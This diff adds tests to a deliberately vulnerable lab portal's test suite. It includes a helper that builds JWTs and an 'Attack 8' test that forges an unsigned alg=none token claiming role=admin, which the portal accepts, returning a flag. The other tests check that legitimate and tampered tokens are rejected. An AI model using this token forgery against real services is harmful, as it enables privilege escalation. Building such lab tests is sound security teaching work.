@@ -2,11 +2,19 @@
 ticket REST API: Attack 4 (cross-customer read / IDOR), Attack 5 (enumeration
 oracle) and Attack 6 (unauthorized overwrite / IDOR write).
 Reuses the secure portal test harness; offline, starts no VM."""
+import base64
+import json
 import os
 import sys
 import unittest
 from pathlib import Path
 from unittest.mock import patch
+
+
+def _jwt(header, payload, sig=""):
+    b = lambda d: base64.urlsafe_b64encode(
+        json.dumps(d, separators=(",", ":")).encode()).rstrip(b"=").decode()
+    return f"{b(header)}.{b(payload)}.{sig}"
 
 sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "rag"))
 from lab_flags import flag
@@ -63,6 +71,32 @@ class VulnPortal(Portal):
         self.assertEqual(resp.json["flag"], flag("S06"))
         row = self.db.execute("SELECT body FROM tickets WHERE id=3").fetchone()
         self.assertEqual(row[0], "rewritten by alice")
+
+    def _bearer(self, token):
+        return self.client.get("/support/api/admin/flag",
+                               headers={"Authorization": "Bearer " + token})
+
+    def test_attack8_forged_admin_token_escalates(self):
+        # A forged, unsigned (alg=none) token claiming role=admin is accepted.
+        self.login("alice", "Alice-Lab-2026!")   # an ordinary customer
+        forged = _jwt({"alg": "none", "typ": "JWT"}, {"sub": 0, "role": "admin"})
+        resp = self._bearer(forged)
+        self.assertEqual(resp.status_code, 200)
+        self.assertEqual(resp.json["flag"], flag("S08"))
+
+    def test_attack8_legit_customer_token_denied(self):
+        # The properly-signed customer token the server issues has role=customer.
+        self.login("alice", "Alice-Lab-2026!")
+        token = self.post("token").json["token"]
+        self.assertEqual(self._bearer(token).status_code, 403)
+
+    def test_attack8_tampered_signature_rejected(self):
+        # Keeping alg=HS256 but editing the payload breaks the signature.
+        self.login("alice", "Alice-Lab-2026!")
+        token = self.post("token").json["token"]
+        h, _p, s = token.split(".")
+        tampered = _jwt({"alg": "HS256", "typ": "JWT"}, {"sub": 0, "role": "admin"}, s)
+        self.assertEqual(self._bearer(tampered).status_code, 401)
 
 
 if __name__ == "__main__":
